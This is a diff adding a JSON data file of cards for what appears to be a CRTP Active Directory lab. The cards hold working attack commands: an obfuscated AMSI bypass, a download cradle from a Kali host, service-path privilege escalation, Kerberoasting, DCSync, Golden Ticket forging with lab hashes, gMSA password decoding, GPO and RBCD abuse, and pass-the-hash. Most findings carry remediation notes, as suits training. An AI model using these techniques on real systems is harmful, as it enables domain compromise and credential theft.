@@ -1,0 +1,669 @@
+{
+  "version": 1,
+  "id": "crtp-active-directory-lab",
+  "title": "CRTP Active Directory Lab",
+  "category": "Active Directory",
+  "referenceRoute": "tools/crtp-active-directory-lab.html",
+  "sourceFiles": [
+    {
+      "file": "data/crtp/04-crtp-detailed-report.html",
+      "blob": "0bf45937743ba08f503fab35962967dec52b5e3c"
+    },
+    {
+      "file": "data/crtp/05-infra-and-accounts.html",
+      "blob": "c62228bc2d134d7599b1ba79c6ed9018b7b6ec7b"
+    }
+  ],
+  "cards": [
+    {
+      "id": "CRTP-00",
+      "canonicalId": "CANON-crtp-00-tooling-powershell-bypass",
+      "context": "report",
+      "finding": "prep",
+      "title": "Tooling & PowerShell bypass",
+      "label": "Tooling & PowerShell bypass",
+      "kind": "code",
+      "description": "Stage these tools on the WS-01 foothold (or load them in memory from Kali's web server). Windows: PowerView.ps1, PowerUp.ps1, Rubeus.exe, SafetyKatz.exe / Invoke-Mimikatz.ps1, SharpHound.exe, PowerUpSQL.ps1, SharpGPOAbuse.exe, Powermad.ps1. Kali: Impacket, netexec, evil-winrm, BloodHound, hashcat.",
+      "code": "# Allow scripts in this process only:\nSet-ExecutionPolicy Bypass -Scope Process -Force\n\n# AMSI bypass (obfuscated, so the string itself isn't signatured):\n$a='System.Management.Automation.A'+'msiUtils';$f='amsiInit'+'Failed'\n[Ref].Assembly.GetType($a).GetField($f,'NonPublic,Static').SetValue($null,$true)\n\n# Load a tool in memory from Kali (nothing touches disk):\nIEX (New-Object Net.WebClient).DownloadString('http://192.168.56.10/PowerView.ps1')",
+      "meta": "",
+      "impact": "",
+      "remediation": "",
+      "technicalDetails": {
+        "prerequisites": "Use the isolated CRTP lab state defined for Tooling & PowerShell bypass.",
+        "expected_output": "Why: Execution Policy blocks script files, AMSI scans script content for known-malicious signatures, and the download cradle avoids writing flagged files to disk where on-disk AV would catch them. See 03-recon-and-powershell-bypass.html for every bypass method in depth.",
+        "error_handling": "If the expected lab state is not reached, re-run this finding's enumeration block and confirm the documented identity, host and Kerberos/session context before continuing.",
+        "alternatives": "# Load a tool in memory from Kali (nothing touches disk):"
+      },
+      "source": {
+        "file": "data/crtp/04-crtp-detailed-report.html",
+        "blob": "0bf45937743ba08f503fab35962967dec52b5e3c",
+        "anchor": "prep"
+      }
+    },
+    {
+      "id": "CRTP-01",
+      "canonicalId": "CANON-crtp-01-domain-enumeration",
+      "context": "report",
+      "finding": "f1",
+      "title": "Domain enumeration",
+      "label": "Domain enumeration",
+      "kind": "code",
+      "description": "Any authenticated user can read the bulk of Active Directory. Before exploiting anything, map users, groups, computers, ACLs, delegation, SPNs and trusts so you know the shortest path to Domain Admin.",
+      "code": "Import-Module .\\PowerView.ps1\nGet-Domain                          # domain name, functional level\nGet-DomainSID                       # SAVE THIS - needed for Golden Tickets\nGet-DomainController                # DC-CHILD (192.168.56.5)\nGet-DomainUser -SPN                 # Kerberoastable accounts\nGet-DomainUser -PreauthNotRequired  # AS-REP roastable accounts\nGet-DomainComputer -Unconstrained   # unconstrained delegation hosts\nGet-DomainUser -TrustedToAuth       # constrained delegation accounts\nFind-InterestingDomainAcl -ResolveGUIDs | ? {$_.IdentityReferenceName -eq 'studentuser'}\nGet-DomainTrust                     # cross-domain / cross-forest trusts\n\n# On WS-01:\n.\\SharpHound.exe -c All,GPOLocalGroup --zipfilename dcorp\n# Or from Kali:\nbloodhound-python -u studentuser -p 'Passw0rd@123' -d dollarcorp.moneycorp.local -ns 192.168.56.5 -c All",
+      "meta": "Phase 1 · do this first — every later attack is chosen from what you find here.",
+      "impact": "",
+      "remediation": "You can't stop authenticated reads; detect mass LDAP/SharpHound collection, tier the admin model, and minimise excessive ACLs so the graph has no short paths.",
+      "technicalDetails": {
+        "prerequisites": "Phase 1 · do this first — every later attack is chosen from what you find here. — Any authenticated user can read the bulk of Active Directory. Before exploiting anything, map users, groups, computers, ACLs, delegation, SPNs and trusts so you know the shortest path to Domain Admin.",
+        "expected_output": "Expected lab result: DomainSID : S-1-5-21-...                     (dollarcorp) | Kerberoastable : svc-web, svc-sql | AS-REP         : aspreuser | Unconstrained  : SRV-01 | Constrained    : svc-sql -> CIFS/dc-child | ACL (studentuser): GenericAll -> appadmin, GenericWrite -> WS-01 | Trusts: moneycorp.local (ParentChild), eurocorp.local (Forest)",
+        "error_handling": "Why: BloodHound turns the raw ACL/session data into a graph — mark studentuser as \"Owned\" and run \"Shortest Path to Domain Admins\" to see the studentuser → appadmin → DCSync chain visually.",
+        "alternatives": "# Or from Kali:"
+      },
+      "source": {
+        "file": "data/crtp/04-crtp-detailed-report.html",
+        "blob": "0bf45937743ba08f503fab35962967dec52b5e3c",
+        "anchor": "f1"
+      }
+    },
+    {
+      "id": "CRTP-02",
+      "canonicalId": "CANON-crtp-02-local-privilege-escalation-unquoted-service-path",
+      "context": "report",
+      "finding": "f2",
+      "title": "Local privilege escalation — unquoted service path",
+      "label": "Local privilege escalation — unquoted service path",
+      "kind": "code",
+      "description": "The service LabVulnSvc has an unquoted ImagePath with a space ( C:\\Lab Apps\\Vuln Service\\svc.exe ) and a writable intervening folder. Windows, parsing an unquoted path with spaces, tries C:\\Lab Apps\\Vuln.exe before the real binary — and you can write there.",
+      "code": "Import-Module .\\PowerUp.ps1\nInvoke-AllChecks\n\n# 1) Build a payload that makes studentuser a local admin:\n#    (on Kali) msfvenom -p windows/x64/exec CMD='net localgroup administrators dollarcorp\\studentuser /add' -f exe -o Vuln.exe\n# 2) Drop it on the path Windows checks first:\nCopy-Item .\\Vuln.exe 'C:\\Lab Apps\\Vuln.exe'\n# 3) Trigger the service (or reboot - it is auto-start):\nRestart-Service LabVulnSvc -ErrorAction SilentlyContinue ; sc.exe start LabVulnSvc\n\nnet localgroup administrators",
+      "meta": "Phase 1 · Target: WS-01 · Result: SYSTEM on WS-01",
+      "impact": "SYSTEM on WS-01 → dump local secrets, the machine account, and any cached credentials; begin lateral movement.",
+      "remediation": "Quote every service binPath ; remove write access from intervening directories; run services as least-privilege accounts.",
+      "technicalDetails": {
+        "prerequisites": "Phase 1 · Target: WS-01 · Result: SYSTEM on WS-01 — The service LabVulnSvc has an unquoted ImagePath with a space ( C:\\Lab Apps\\Vuln Service\\svc.exe ) and a writable intervening folder. Windows, parsing an unquoted path with spaces, tries C:\\Lab Apps\\Vuln.exe before the real binary — and you can write there.",
+        "expected_output": "Expected lab result: [*] Checking for unquoted service paths... | ServiceName  : LabVulnSvc | Path         : C:\\Lab Apps\\Vuln Service\\svc.exe | ModifiablePath : C:\\Lab Apps   (BUILTIN\\Users -> write)",
+        "error_handling": "If the expected lab state is not reached, re-run this finding's enumeration block and confirm the documented identity, host and Kerberos/session context before continuing.",
+        "alternatives": "Step by step: the service runs as SYSTEM. Because the path is unquoted, SYSTEM launches C:\\Lab Apps\\Vuln.exe (your payload) instead of the real binary, running your command with SYSTEM rights — adding your user to local Administrators."
+      },
+      "source": {
+        "file": "data/crtp/04-crtp-detailed-report.html",
+        "blob": "0bf45937743ba08f503fab35962967dec52b5e3c",
+        "anchor": "f2"
+      }
+    },
+    {
+      "id": "CRTP-03",
+      "canonicalId": "CANON-crtp-03-kerberoasting-svc-web",
+      "context": "report",
+      "finding": "f3",
+      "title": "Kerberoasting — svc-web",
+      "label": "Kerberoasting — svc-web",
+      "kind": "code",
+      "description": "Any user can request a Kerberos service ticket (TGS) for any account that has an SPN. The ticket is encrypted with the service account's password hash, so you can crack it offline to recover the cleartext.",
+      "code": "Get-DomainUser -SPN | select samaccountname,serviceprincipalname\n\n# Windows (Rubeus) - request & extract the hash:\n.\\Rubeus.exe kerberoast /user:svc-web /nowrap\n\n# Crack it offline on Kali:\nhashcat -m 13100 svc-web.hash /usr/share/wordlists/rockyou.txt\n\n# Alternative - from Kali, no Windows needed:\nimpacket-GetUserSPNs dollarcorp.moneycorp.local/studentuser:'Passw0rd@123' -dc-ip 192.168.56.5 -request",
+      "meta": "Phase 2 · Target: svc-web (SPN HTTP/srv-01) · crackable password",
+      "impact": "Recovers svc-web cleartext ( Summer2026 ) — reusable creds and a stepping stone to delegation abuse.",
+      "remediation": "Use 25+ char managed passwords or (g)MSAs for SPN accounts; enforce AES; alert on RC4 TGS requests (event 4769).",
+      "technicalDetails": {
+        "prerequisites": "Phase 2 · Target: svc-web (SPN HTTP/srv-01) · crackable password — Any user can request a Kerberos service ticket (TGS) for any account that has an SPN. The ticket is encrypted with the service account's password hash, so you can crack it offline to recover the cleartext.",
+        "expected_output": "Impact/result: Recovers svc-web cleartext ( Summer2026 ) — reusable creds and a stepping stone to delegation abuse.",
+        "error_handling": "If the expected lab state is not reached, re-run this finding's enumeration block and confirm the documented identity, host and Kerberos/session context before continuing.",
+        "alternatives": "# Windows (Rubeus) - request & extract the hash: · # Crack it offline on Kali: · # Alternative - from Kali, no Windows needed:"
+      },
+      "source": {
+        "file": "data/crtp/04-crtp-detailed-report.html",
+        "blob": "0bf45937743ba08f503fab35962967dec52b5e3c",
+        "anchor": "f3"
+      }
+    },
+    {
+      "id": "CRTP-04",
+      "canonicalId": "CANON-crtp-04-as-rep-roasting-aspreuser",
+      "context": "report",
+      "finding": "f4",
+      "title": "AS-REP roasting — aspreuser",
+      "label": "AS-REP roasting — aspreuser",
+      "kind": "code",
+      "description": "Accounts with \"Do not require Kerberos pre-authentication\" set will hand out an AS-REP encrypted with the user's key to anyone who asks — crackable offline, no credentials needed.",
+      "code": "Get-DomainUser -PreauthNotRequired | select samaccountname\n\n# Windows:\n.\\Rubeus.exe asreproast /user:aspreuser /nowrap\n# Crack:\nhashcat -m 18200 aspreuser.hash /usr/share/wordlists/rockyou.txt\n# Kali alternative (also discovers vulnerable users):\nimpacket-GetNPUsers dollarcorp.moneycorp.local/ -usersfile users.txt -dc-ip 192.168.56.5 -no-pass",
+      "meta": "Phase 2 · Target: aspreuser (pre-auth disabled)",
+      "impact": "Recovers aspreuser credentials for reuse.",
+      "remediation": "Never disable pre-auth; strong passwords; alert on AS-REQ with pre-auth=0 (event 4768).",
+      "technicalDetails": {
+        "prerequisites": "Phase 2 · Target: aspreuser (pre-auth disabled) — Accounts with \"Do not require Kerberos pre-authentication\" set will hand out an AS-REP encrypted with the user's key to anyone who asks — crackable offline, no credentials needed.",
+        "expected_output": "Impact/result: Recovers aspreuser credentials for reuse.",
+        "error_handling": "If the expected lab state is not reached, re-run this finding's enumeration block and confirm the documented identity, host and Kerberos/session context before continuing.",
+        "alternatives": "# Windows: · # Kali alternative (also discovers vulnerable users):"
+      },
+      "source": {
+        "file": "data/crtp/04-crtp-detailed-report.html",
+        "blob": "0bf45937743ba08f503fab35962967dec52b5e3c",
+        "anchor": "f4"
+      }
+    },
+    {
+      "id": "CRTP-05",
+      "canonicalId": "CANON-crtp-05-acl-abuse-genericall-over-appadmin",
+      "context": "report",
+      "finding": "f5",
+      "title": "ACL abuse — GenericAll over appadmin",
+      "label": "ACL abuse — GenericAll over appadmin",
+      "kind": "code",
+      "description": "This finding chains three abuses: (1) an abusable ACL — studentuser holds GenericAll over the appadmin user object, so you can reset its password; (2) you then authenticate as appadmin (get/inject its TGT); (3) appadmin holds DCSync (replication) rights , so you dump any account's hash — including krbtgt .",
+      "code": "Import-Module .\\PowerView.ps1\nwhoami ; whoami /groups                     # confirm you're low-priv studentuser\n\n# build the set of SIDs that represent you (your account + your groups):\n$me = (Get-DomainUser studentuser).objectsid\n$mysids = @($me)\n$mysids += (Get-DomainGroup -MemberIdentity studentuser).objectsid\n\n# find every dangerous right YOU hold anywhere in the domain:\nFind-InterestingDomainAcl -ResolveGUIDs |\n  ? { $_.SecurityIdentifier -in $mysids } |\n  select IdentityReferenceName, ActiveDirectoryRights, ObjectDN\n\nGet-DomainUser -Identity 'CN=Application Admin,CN=Users,DC=dollarcorp,DC=moneycorp,DC=local' |\n  select samaccountname, name, distinguishedname\n\nSet-DomainUserPassword -Identity appadmin -AccountPassword (ConvertTo-SecureString 'Appadmin@123' -AsPlainText -Force)\n\n.\\Rubeus.exe asktgt /user:appadmin /password:Appadmin@123 /domain:dollarcorp.moneycorp.local /ptt /nowrap\n\nImport-Module .\\Invoke-Mimikatz.ps1\nInvoke-Mimikatz -Command '\"lsadump::dcsync /domain:dollarcorp.moneycorp.local /user:dollarcorp\\krbtgt\"'\n\n# Kali alternative (passes creds explicitly - no context confusion):\nimpacket-secretsdump 'dollarcorp/appadmin:Appadmin@123@192.168.56.5' -just-dc\n\n# Use the krbtgt hash + domain SID straight from the DCSync output above.\n# Example values from this lab's dump:\n#   krbtgt NTLM : b664ab1162dab9e4d999bc36a400d304\n#   krbtgt AES256: 2b0096f78131ba069652cb7599f55c2072be3c9229d92f46aad40456c0107270\n#   domain SID  : S-1-5-21-3017209922-1843412119-1131057763\n\nInvoke-Mimikatz -Command '\"kerberos::golden /user:Administrator /domain:dollarcorp.moneycorp.local /sid:S-1-5-21-3017209922-1843412119-1131057763 /krbtgt:b664ab1162dab9e4d999bc36a400d304 /ptt\"'\n\n# Stealthier - use the AES256 key instead of the RC4/NTLM hash:\n# Invoke-Mimikatz -Command '\"kerberos::golden /user:Administrator /domain:dollarcorp.moneycorp.local /sid:S-1-5-21-3017209922-1843412119-1131057763 /aes256:2b0096f78131ba069652cb7599f55c2072be3c9229d92f46aad40456c0107270 /ptt\"'\n\n# Verify you are now Domain Admin:\nklist\ndir \\\\dc-child.dollarcorp.moneycorp.local\\c$\n\n# Kali alternative (forge + use the ticket):\n# impacket-ticketer -nthash b664ab1162dab9e4d999bc36a400d304 -domain-sid S-1-5-21-3017209922-1843412119-1131057763 -domain dollarcorp.moneycorp.local Administrator\n# export KRB5CCNAME=Administrator.ccache\n# impacket-psexec -k -no-pass dollarcorp/Administrator@dc-child.dollarcorp.moneycorp.local",
+      "meta": "Phase 3 · This is the main road to DCSync",
+      "impact": "ACL control of appadmin → DCSync → krbtgt hash → Golden Ticket → Domain Admin , then Enterprise Admin. Full domain/forest compromise.",
+      "remediation": "Audit and remove non-tier-0 write ACLs on privileged objects ( Find-InterestingDomainAcl ); restrict replication rights to DCs only; alert on DsGetNCChanges from non-DC principals and on password resets of sensitive accounts.",
+      "technicalDetails": {
+        "prerequisites": "Phase 3 · This is the main road to DCSync — This finding chains three abuses: (1) an abusable ACL — studentuser holds GenericAll over the appadmin user object, so you can reset its password; (2) you then authenticate as appadmin (get/inject its TGT); (3) appadmin holds DCSync (replication) rights , so you dump any account's hash — including krbtgt .",
+        "expected_output": "Impact/result: ACL control of appadmin → DCSync → krbtgt hash → Golden Ticket → Domain Admin , then Enterprise Admin. Full domain/forest compromise.",
+        "error_handling": "Why: you don't know the target name in advance — this reveals it. The ObjectDN in the result (e.g. CN=Application Admin,CN=Users,… ) is how you learn which object you control. It also shows GenericWrite → WS-01 (the RBCD path, §9).",
+        "alternatives": "Why: GenericAll = full control, so you can overwrite appadmin's password. (Stealthier alternative: set a temporary SPN on appadmin and Kerberoast it instead of resetting.)"
+      },
+      "source": {
+        "file": "data/crtp/04-crtp-detailed-report.html",
+        "blob": "0bf45937743ba08f503fab35962967dec52b5e3c",
+        "anchor": "f5"
+      }
+    },
+    {
+      "id": "CRTP-06",
+      "canonicalId": "CANON-crtp-06-laps-password-read-ws-01",
+      "context": "report",
+      "finding": "f6",
+      "title": "LAPS password read — WS-01",
+      "label": "LAPS password read — WS-01",
+      "kind": "code",
+      "description": "LAPS stores each machine's randomized local-admin password in AD ( ms-Mcs-AdmPwd ). studentuser has delegated read on the Workstations OU, so it can read WS-01's local Administrator password.",
+      "code": "# Who can read LAPS on which computers:\nGet-DomainObjectAcl -Identity WS-01 -ResolveGUIDs | ? {$_.ObjectAceType -like '*ms-Mcs-AdmPwd*'}\n\n# Read the attribute (as studentuser):\nGet-DomainObject -Identity WS-01 -Properties ms-Mcs-AdmPwd\n# From Kali:\nnetexec ldap 192.168.56.5 -u studentuser -p 'Passw0rd@123' -d dollarcorp.moneycorp.local -M laps",
+      "meta": "Phase 3 · Alternate route to local admin on WS-01",
+      "impact": "Local admin on WS-01 → LSASS dump / lateral movement.",
+      "remediation": "Restrict LAPS read to tier-0 admins; audit readers of ms-Mcs-AdmPwd .",
+      "technicalDetails": {
+        "prerequisites": "Phase 3 · Alternate route to local admin on WS-01 — LAPS stores each machine's randomized local-admin password in AD ( ms-Mcs-AdmPwd ). studentuser has delegated read on the Workstations OU, so it can read WS-01's local Administrator password.",
+        "expected_output": "Impact/result: Local admin on WS-01 → LSASS dump / lateral movement.",
+        "error_handling": "If the expected lab state is not reached, re-run this finding's enumeration block and confirm the documented identity, host and Kerberos/session context before continuing.",
+        "alternatives": "# From Kali:"
+      },
+      "source": {
+        "file": "data/crtp/04-crtp-detailed-report.html",
+        "blob": "0bf45937743ba08f503fab35962967dec52b5e3c",
+        "anchor": "f6"
+      }
+    },
+    {
+      "id": "CRTP-07",
+      "canonicalId": "CANON-crtp-07-gmsa-password-read-domain-admin",
+      "context": "report",
+      "finding": "f7",
+      "title": "gMSA password read → Domain Admin",
+      "label": "gMSA password read → Domain Admin",
+      "kind": "code",
+      "description": "The gMSA gmsa-web$ allows studentuser to retrieve its managed password, and gmsa-web$ is a member of Domain Admins . Retrieving its hash = instant DA.",
+      "code": "# No RSAT on WS-01? Enumerate the gMSA with PowerView:\nGet-DomainObject -LDAPFilter '(objectClass=msDS-GroupManagedServiceAccount)' -Properties samaccountname,memberof,'msds-allowedtoretrievemanagedpassword'\n\n# Confirm WHO may read the password, and that gmsa-web$ is a Domain Admin:\n$gmsa = Get-DomainObject -Identity gmsa-web -Properties 'msds-groupmsamembership'\n$sd = New-Object System.DirectoryServices.ActiveDirectorySecurity\n$sd.SetSecurityDescriptorBinaryForm($gmsa.'msds-groupmsamembership')\n$sd.Access | select IdentityReference, ActiveDirectoryRights\n# -> DOLLARCORP\\studentuser  GenericAll   (and gmsa-web$ is in Domain Admins)\n\n# 1) Read the managed-password blob over a SEALED bind, passing creds explicitly\n#    (ambient-context / $null,$null negotiates signing-only -> operationsError)\n$path = \"LDAP://CN=gmsa-web,CN=Managed Service Accounts,DC=dollarcorp,DC=moneycorp,DC=local\"\n$at   = [System.DirectoryServices.AuthenticationTypes]\"Secure,Sealing\"\n$de   = New-Object System.DirectoryServices.DirectoryEntry($path,'DOLLARCORP\\studentuser','Passw0rd@123',$at)\n$de.RefreshCache(\"msDS-ManagedPassword\")\n$blob = [byte[]]$de.Properties[\"msDS-ManagedPassword\"].Value\n$blob.Length    # ~290 = success\n\n# 2a) Decode -> NT hash the easy way IF DSInternals is present:\nImport-Module DSInternals\nConvertFrom-ADManagedPasswordBlob $blob    # shows SecureCurrentPassword + NT hash\n\n# 2b) No DSInternals + no CNG MD4 (Server 2022)? Self-contained MD4 decoder:\nAdd-Type -TypeDefinition @\"\nusing System;\npublic static class Md4 {\n  static uint ROL(uint v,int s){return (v<<s)|(v>>(32-s));}\n  static uint F(uint x,uint y,uint z){return (x&y)|(~x&z);}\n  static uint G(uint x,uint y,uint z){return (x&y)|(x&z)|(y&z);}\n  static uint H(uint x,uint y,uint z){return x^y^z;}\n  public static byte[] Hash(byte[] input){\n    uint A=0x67452301,B=0xefcdab89,C=0x98badcfe,D=0x10325476;\n    int o=input.Length; int pad=((56-(o+1)%64+64)%64)+1;\n    byte[] m=new byte[o+pad+8]; Array.Copy(input,m,o); m[o]=0x80;\n    ulong bl=(ulong)o*8; for(int i=0;i<8;i++) m[m.Length-8+i]=(byte)(bl>>(8*i));\n    for(int off=0;off<m.Length;off+=64){\n      uint[] X=new uint[16]; for(int i=0;i<16;i++) X[i]=BitConverter.ToUInt32(m,off+i*4);\n      uint a=A,b=B,c=C,d=D;\n      int[] k1={0,1,2,3,4,5,6,7,8,9,10,11,12,13,14,15}; int[] s1={3,7,11,19};\n      for(int i=0;i<16;i+=4){a=ROL(a+F(b,c,d)+X[k1[i]],s1[0]);d=ROL(d+F(a,b,c)+X[k1[i+1]],s1[1]);c=ROL(c+F(d,a,b)+X[k1[i+2]],s1[2]);b=ROL(b+F(c,d,a)+X[k1[i+3]],s1[3]);}\n      int[] k2={0,4,8,12,1,5,9,13,2,6,10,14,3,7,11,15}; int[] s2={3,5,9,13};\n      for(int i=0;i<16;i+=4){a=ROL(a+G(b,c,d)+X[k2[i]]+0x5A827999U,s2[0]);d=ROL(d+G(a,b,c)+X[k2[i+1]]+0x5A827999U,s2[1]);c=ROL(c+G(d,a,b)+X[k2[i+2]]+0x5A827999U,s2[2]);b=ROL(b+G(c,d,a)+X[k2[i+3]]+0x5A827999U,s2[3]);}\n      int[] k3={0,8,4,12,2,10,6,14,1,9,5,13,3,11,7,15}; int[] s3={3,9,11,15};\n      for(int i=0;i<16;i+=4){a=ROL(a+H(b,c,d)+X[k3[i]]+0x6ED9EBA1U,s3[0]);d=ROL(d+H(a,b,c)+X[k3[i+1]]+0x6ED9EBA1U,s3[1]);c=ROL(c+H(d,a,b)+X[k3[i+2]]+0x6ED9EBA1U,s3[2]);b=ROL(b+H(c,d,a)+X[k3[i+3]]+0x6ED9EBA1U,s3[3]);}\n      A+=a;B+=b;C+=c;D+=d;\n    }\n    byte[] r=new byte[16];\n    Array.Copy(BitConverter.GetBytes(A),0,r,0,4); Array.Copy(BitConverter.GetBytes(B),0,r,4,4);\n    Array.Copy(BitConverter.GetBytes(C),0,r,8,4); Array.Copy(BitConverter.GetBytes(D),0,r,12,4);\n    return r;\n  }\n}\n\"@\n$cpo = [BitConverter]::ToUInt16($blob,8)          # CurrentPassword offset (=16)\n$cur = New-Object byte[] 256\n[Array]::Copy($blob,$cpo,$cur,0,256)\n$ntlm = ([Md4]::Hash($cur) | % { $_.ToString('x2') }) -join ''\n\"gmsa-web`$ NTLM = $ntlm\"\n# verified result (rotates every 30 days): 7dae25296f4b6af43658a7a1cddbc140\n\n# 3) Pass-the-Hash as the DA gMSA and inject a TGT  (run INTERACTIVELY - RDP/console)\n.\\Rubeus.exe asktgt /user:gmsa-web$ /rc4:<nthash> /domain:dollarcorp.moneycorp.local /dc:dc-child.dollarcorp.moneycorp.local /ptt\n\n# 4) Confirm Domain Admin\ndir \\\\dc-child.dollarcorp.moneycorp.local\\C$\n\n# Kali alternative (reads + decodes in one step; avoids all of the above):\nnxc ldap dc-child.dollarcorp.moneycorp.local -u studentuser -p 'Passw0rd@123' --gmsa\npython3 gMSADumper.py -u studentuser -p 'Passw0rd@123' -d dollarcorp.moneycorp.local",
+      "meta": "Phase 3 · Fast path straight to DA",
+      "impact": "Immediate Domain Admin on dollarcorp.",
+      "remediation": "On this box Get-ADServiceAccount fails (no RSAT), GMSAPasswordReader.exe and a plain [ADSI] bind return \"An operations error occurred\" , DSInternals is not installed, and MD4 was removed from CNG on Server 2022. The working method below reads the blob over a sealed LDAP bind with explicit credentials and decodes it with a self-contained MD4.",
+      "technicalDetails": {
+        "prerequisites": "Phase 3 · Fast path straight to DA — The gMSA gmsa-web$ allows studentuser to retrieve its managed password, and gmsa-web$ is a member of Domain Admins . Retrieving its hash = instant DA.",
+        "expected_output": "Impact/result: Immediate Domain Admin on dollarcorp.",
+        "error_handling": "Why: asktgt /ptt injects a Domain Admin ticket for gmsa-web$ . Run it in an interactive session &mdash; over WinRM, /ptt fails with Error 1312 (no logon session) even though the TGT request itself succeeds.",
+        "alternatives": "# Kali alternative (reads + decodes in one step; avoids all of the above):"
+      },
+      "source": {
+        "file": "data/crtp/04-crtp-detailed-report.html",
+        "blob": "0bf45937743ba08f503fab35962967dec52b5e3c",
+        "anchor": "f7"
+      }
+    },
+    {
+      "id": "CRTP-08",
+      "canonicalId": "CANON-crtp-08-gpo-abuse-lab-workstation-policy",
+      "context": "report",
+      "finding": "f8",
+      "title": "GPO abuse — Lab-Workstation-Policy",
+      "label": "GPO abuse — Lab-Workstation-Policy",
+      "kind": "code",
+      "description": "studentuser has edit rights over the GPO Lab-Workstation-Policy , which is linked to the OU containing WS-01. Editing the GPO pushes code / local-admin membership to every computer in scope.",
+      "code": "Get-DomainGPO | Get-DomainObjectAcl -ResolveGUIDs |\n  ? { $_.ActiveDirectoryRights -match 'Write' -and $_.SecurityIdentifier -eq (Get-DomainUser studentuser).objectsid }\n\n# Resolve the editable GPO's GUID (from ObjectDN above) to its friendly name:\nGet-DomainGPO -Identity '{5974DFE7-21FD-4FC1-9542-776953A76C5C}' | select displayname, gpcfilesyspath\n# -> displayname = Lab-Workstation-Policy\n\n# Better - enumerate GPO -> OU relationships directly\nGet-DomainOU | select name, gplink\n\n# Confirm WS-01 sits in the Workstations OU (closes the loop)\nGet-DomainComputer WS-01 | select name, distinguishedname\n\n# Who can edit GPOs (the usual attack goal)\nGet-DomainGPO | Get-DomainObjectAcl -ResolveGUIDs |\n  ? { $_.ActiveDirectoryRights -match 'WriteProperty|GenericAll|GenericWrite|WriteDacl' }\n\n.\\SharpGPOAbuse.exe --AddLocalAdmin --UserAccount studentuser --GPOName \"Lab-Workstation-Policy\"\n# on the target (or wait for refresh):\ngpupdate /force",
+      "meta": "Phase 3 · Target: GPO linked to the Workstations OU (WS-01)",
+      "impact": "Local admin / code execution on all computers in the OU.",
+      "remediation": "Restrict GPO-edit delegation to tier-0; monitor GPO version/file changes.",
+      "technicalDetails": {
+        "prerequisites": "Phase 3 · Target: GPO linked to the Workstations OU (WS-01) — studentuser has edit rights over the GPO Lab-Workstation-Policy , which is linked to the OU containing WS-01. Editing the GPO pushes code / local-admin membership to every computer in scope.",
+        "expected_output": "Impact/result: Local admin / code execution on all computers in the OU.",
+        "error_handling": "If the expected lab state is not reached, re-run this finding's enumeration block and confirm the documented identity, host and Kerberos/session context before continuing.",
+        "alternatives": "Use the alternate Windows/Kali path preserved in the same CRTP finding when present; otherwise keep the source sequence unchanged."
+      },
+      "source": {
+        "file": "data/crtp/04-crtp-detailed-report.html",
+        "blob": "0bf45937743ba08f503fab35962967dec52b5e3c",
+        "anchor": "f8"
+      }
+    },
+    {
+      "id": "CRTP-09",
+      "canonicalId": "CANON-crtp-09-resource-based-constrained-delegation-rbcd",
+      "context": "report",
+      "finding": "f9",
+      "title": "Resource-based constrained delegation (RBCD)",
+      "label": "Resource-based constrained delegation (RBCD)",
+      "kind": "code",
+      "description": "With GenericWrite on the WS-01 computer object you can set msDS-AllowedToActOnBehalfOfOtherIdentity to an account you control, then use S4U to impersonate any user (e.g. Administrator) to WS-01.",
+      "code": "Get-DomainComputer WS-01 | select name,msds-allowedtoactonbehalfofotheridentity\nGet-DomainObjectAcl -Identity WS-01 -ResolveGUIDs | ? {$_.SecurityIdentifier -eq (Get-DomainUser studentuser).objectsid}\n\n# 1) Create a computer account you control (Powermad):\nNew-MachineAccount -MachineAccount fakepc -Password (ConvertTo-SecureString 'Fake123!' -AsPlainText -Force)\n# 2) Point WS-01's RBCD at it:\nSet-DomainRBCD -Identity WS-01 -DelegateFrom fakepc$\n# 3) S4U - get a ticket to WS-01 as Administrator:\n.\\Rubeus.exe hash /password:Fake123! /user:fakepc$ /domain:dollarcorp.moneycorp.local\n.\\Rubeus.exe s4u /user:fakepc$ /rc4:<hash> /impersonateuser:Administrator /msdsspn:cifs/ws-01 /ptt\nls \\\\ws-01\\c$",
+      "meta": "Phase 3 · studentuser has GenericWrite over WS-01",
+      "impact": "SYSTEM on WS-01 via impersonation.",
+      "remediation": "Remove write rights on computer objects; monitor the RBCD attribute.",
+      "technicalDetails": {
+        "prerequisites": "Phase 3 · studentuser has GenericWrite over WS-01 — With GenericWrite on the WS-01 computer object you can set msDS-AllowedToActOnBehalfOfOtherIdentity to an account you control, then use S4U to impersonate any user (e.g. Administrator) to WS-01.",
+        "expected_output": "Impact/result: SYSTEM on WS-01 via impersonation.",
+        "error_handling": "If the expected lab state is not reached, re-run this finding's enumeration block and confirm the documented identity, host and Kerberos/session context before continuing.",
+        "alternatives": "# 3) S4U - get a ticket to WS-01 as Administrator:"
+      },
+      "source": {
+        "file": "data/crtp/04-crtp-detailed-report.html",
+        "blob": "0bf45937743ba08f503fab35962967dec52b5e3c",
+        "anchor": "f9"
+      }
+    },
+    {
+      "id": "CRTP-10",
+      "canonicalId": "CANON-crtp-10-lateral-movement",
+      "context": "report",
+      "finding": "f10",
+      "title": "Lateral movement",
+      "label": "Lateral movement",
+      "kind": "code",
+      "description": "Reuse recovered passwords/hashes/tickets to execute on other hosts — Pass-the-Hash, Over-Pass-the-Hash, Pass-the-Ticket.",
+      "code": "Find-LocalAdminAccess                 # where am I already admin\nGet-NetSession -ComputerName srv-01   # who is connected to SRV-01\n\n# Over-Pass-the-Hash (hash -> TGT -> use it):\n.\\Rubeus.exe asktgt /user:svc-web /rc4:<hash> /ptt ; Enter-PSSession srv-01\n# Pass-the-Hash from Kali:\nimpacket-wmiexec -hashes :<nthash> dollarcorp/svc-web@192.168.56.21\nevil-winrm -i 192.168.56.21 -u svc-web -H <nthash>\nnetexec smb 192.168.56.0/24 -u svc-web -H <nthash>",
+      "meta": "Phase 4 · Move from WS-01 to SRV-01",
+      "impact": "Code execution on other hosts; reach the box holding the DA session.",
+      "remediation": "LAPS (unique local passwords), Credential Guard, deny workstation-to-workstation SMB/WinRM.",
+      "technicalDetails": {
+        "prerequisites": "Phase 4 · Move from WS-01 to SRV-01 — Reuse recovered passwords/hashes/tickets to execute on other hosts — Pass-the-Hash, Over-Pass-the-Hash, Pass-the-Ticket.",
+        "expected_output": "Impact/result: Code execution on other hosts; reach the box holding the DA session.",
+        "error_handling": "If the expected lab state is not reached, re-run this finding's enumeration block and confirm the documented identity, host and Kerberos/session context before continuing.",
+        "alternatives": "# Pass-the-Hash from Kali:"
+      },
+      "source": {
+        "file": "data/crtp/04-crtp-detailed-report.html",
+        "blob": "0bf45937743ba08f503fab35962967dec52b5e3c",
+        "anchor": "f10"
